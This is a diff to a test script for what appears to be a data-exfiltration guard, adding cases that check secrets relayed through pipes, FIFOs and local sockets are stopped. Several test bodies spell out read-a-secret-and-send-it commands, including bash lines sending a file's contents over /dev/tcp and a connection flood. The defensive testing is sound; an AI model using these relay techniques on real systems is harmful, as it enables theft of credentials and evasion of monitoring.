@@ -188,9 +188,14 @@ def code(body, unit="", exe=sys.executable):
     return [exe, "-c", pre + body]
 
 
+def spawn(args, **kw):
+    """In its own session, or reading its output would mark this test script too."""
+    return subprocess.Popen(args, start_new_session=True, **kw)
+
+
 def run(body, unit="", exe=sys.executable):
     env = dict(os.environ, PYTHONHOME=sys.prefix)
-    r = subprocess.run(code(body, unit, exe), capture_output=True, text=True, timeout=30, env=env)
+    r = subprocess.run(code(body, unit, exe), start_new_session=True, capture_output=True, text=True, timeout=30, env=env)
     time.sleep(0.2)
     return r
 
@@ -260,7 +265,7 @@ run(f"subprocess.run('cat {SECRET} > {T}/drop2', shell=True)")
 nothing_leaves("guard: same, copied with a shell redirect", f"open('{T}/drop2').read()\n" + send(BAD))
 arrives("guard: approved destination works after reading the secret", GOOD, READ + send(GOOD))
 arrives("guard: trusted reader isn't marked", BAD, f"subprocess.run(['{T}/trusted-cat','{SECRET}'],capture_output=True)\n" + send(BAD))
-srvp = subprocess.Popen(code(READ + "s=socket.create_server(('10.77.0.1',7000)); print('up',flush=True)\nc,_=s.accept(); c.sendall(b'hello'); time.sleep(.3)"), stdout=subprocess.PIPE, text=True)
+srvp = spawn(code(READ + "s=socket.create_server(('10.77.0.1',7000)); print('up',flush=True)\nc,_=s.accept(); c.sendall(b'hello'); time.sleep(.3)"), stdout=subprocess.PIPE, text=True)
 srvp.stdout.readline()
 r = sh(f"{n} {sys.executable} -c \"import socket; print(socket.create_connection(('10.77.0.1',7000),2).recv(9))\"", check=False)
 srvp.wait()
@@ -272,8 +277,39 @@ before = len(incidents())
 run(f"open('{T}/decoy').read()")
 check("guard: reading a decoy is an incident by itself", until(lambda: len(incidents()) > before))
 
+# ---------- secrets handed on through pipes and local sockets ----------
+start("guard", ALERTS)
+TCP = f"exec 3<>/dev/tcp/{OUT}/{BAD}"
+
+
+def bash(line):
+    return f"subprocess.run(['bash', '-c', {line!r}])\n"
+
+
+nothing_leaves("relay: curl-style $(cat secret)", bash(f"x=$(cat {SECRET}); {TCP}; echo $x >&3"))
+nothing_leaves("relay: cat secret | sender", bash(f"cat {SECRET} | (read -r a; read -r b; {TCP}; echo $b >&3)"))
+nothing_leaves("relay: helper in its own session", f"""
+os.mkfifo('{T}/fifo')
+subprocess.Popen(['setsid','sh','-c','cat {SECRET} > {T}/fifo'])
+d=open('{T}/fifo').read(); {send(BAD)}""")
+nothing_leaves("relay: socket pair, as Node uses", f"""
+a,b=socket.socketpair()
+if os.fork()==0:
+    b.sendall(open('{SECRET}','rb').read()); os._exit(0)
+d=a.recv(4096); {send(BAD)}""")
+nothing_leaves("relay: local socket written before it is accepted", f"""
+l=socket.socket(socket.AF_UNIX); l.bind('{T}/relay.sock'); l.listen()
+if os.fork()==0:
+    c=socket.socket(socket.AF_UNIX); c.connect('{T}/relay.sock'); c.sendall(open('{SECRET}','rb').read()); os._exit(0)
+os.wait(); c,_=l.accept(); d=c.recv(4096); {send(BAD)}""")
+check("relay: the incident names the file", until(theft("read_send_blocked")))
+os.mkfifo(f"{T}/log")
+writer = spawn(code(f"{READ}open('{T}/log','w').write('started')", unit="/system.slice/api.service"))
+arrives("relay: a log collector elsewhere isn't marked", BAD, f"open('{T}/log').read()\n" + send(BAD), unit="/system.slice")
+writer.wait()
+
 # ---------- restart and crash ----------
-p = subprocess.Popen(code(READ + "print('read',flush=True); sys.stdin.readline()\n" + send(BAD)), stdin=subprocess.PIPE, stdout=subprocess.PIPE, stderr=subprocess.DEVNULL, text=True)
+p = spawn(code(READ + "print('read',flush=True); sys.stdin.readline()\n" + send(BAD)), stdin=subprocess.PIPE, stdout=subprocess.PIPE, stderr=subprocess.DEVNULL, text=True)
 p.stdout.readline()
 stop()
 nothing_leaves("agent killed: protection continues", READ + send(BAD))
@@ -331,9 +367,9 @@ check("learn: incident says likely exposed", until(theft("likely")))
 check("learn: destinations are listed for review", any(f"{OUT}:{BAD}" in x["dest"] for x in ask("learned")["learned"]))
 
 # ---------- isolate ----------
-p = subprocess.Popen(code(f"s=socket.create_connection(('{OUT}',{BAD}),2)\nprint('up',flush=True); sys.stdin.readline(); s.sendall(b'x'*100); time.sleep(.3)"), stdin=subprocess.PIPE, stdout=subprocess.PIPE, text=True)
+p = spawn(code(f"s=socket.create_connection(('{OUT}',{BAD}),2)\nprint('up',flush=True); sys.stdin.readline(); s.sendall(b'x'*100); time.sleep(.3)"), stdin=subprocess.PIPE, stdout=subprocess.PIPE, text=True)
 p.stdout.readline()
-keep = subprocess.Popen(code("s=socket.create_server(('10.77.0.1',7022)); print('up',flush=True)\nc,_=s.accept(); c.sendall(b'shell'); time.sleep(.3)"), stdout=subprocess.PIPE, text=True)
+keep = spawn(code("s=socket.create_server(('10.77.0.1',7022)); print('up',flush=True)\nc,_=s.accept(); c.sendall(b'shell'); time.sleep(.3)"), stdout=subprocess.PIPE, text=True)
 keep.stdout.readline()
 ask({"mode": {"mode": "isolate", "confirm_within": None}})
 before = got.get(BAD, 0)
@@ -487,7 +523,7 @@ check("suggest: the output is a valid config", r.returncode == 0, r.stderr)
 
 # ---------- flood ----------
 start("learn")
-flood = subprocess.Popen(code(f"s=socket.socket(2,2); s.setsockopt(1,6,1)\nfor i in range(400000):\n s.connect(('10.77.%d.%d'%(i>>8&255,i&255),1+i%60000))\nprint('done')"), stdout=subprocess.PIPE, text=True)
+flood = spawn(code(f"s=socket.socket(2,2); s.setsockopt(1,6,1)\nfor i in range(400000):\n s.connect(('10.77.%d.%d'%(i>>8&255,i&255),1+i%60000))\nprint('done')"), stdout=subprocess.PIPE, text=True)
 time.sleep(0.5)
 run(READ + send(BAD, size=5000))
 check("flood: the flood itself completed", "done" in flood.communicate()[0])
@@ -509,7 +545,10 @@ def best(f,n=40000):
 u=socket.socket(2,2)
 fd=os.open('{T}/bench',os.O_RDWR|os.O_CREAT)
 def op(): os.close(os.open('{T}/bench',0))
-print(best(lambda:u.connect(('{OUT}',{GOOD}))),best(lambda:u.connect(('{OUT}',{BAD}))),best(op),best(lambda:os.pwrite(fd,b'x',0)))
+pr,pw=os.pipe(); sa,sb=socket.socketpair()
+def pipe(): os.write(pw,b'x'); os.read(pr,1)
+def pair(): sa.send(b'x'); sb.recv(1)
+print(best(lambda:u.connect(('{OUT}',{GOOD}))),best(lambda:u.connect(('{OUT}',{BAD}))),best(op),best(lambda:os.pwrite(fd,b'x',0)),best(pipe),best(pair))
 """
 on = list(map(float, run(BENCH).stdout.split()))
 time.sleep(1)
@@ -523,7 +562,7 @@ subprocess.run([f"{BIN}/sluiced", "unload", "--pins", PINS], check=True)
 check("unload: removes every hook", not os.path.exists(PINS))
 arrives("unload: traffic flows again", BAD, READ + send(BAD))
 off = list(map(float, run(BENCH).stdout.split()))
-names = ("approved connect", "recorded connect", "file open", "file write")
+names = ("approved connect", "recorded connect", "file open", "file write", "pipe round trip", "local socket round trip")
 print("COST  " + " | ".join(f"{k} +{a - b:.0f} ns ({b:.0f} base)" for k, a, b in zip(names, on, off)))
 print(f"COST  agent memory {rss:.1f} MB | idle CPU {idle:.2f}%")
 recv.kill()
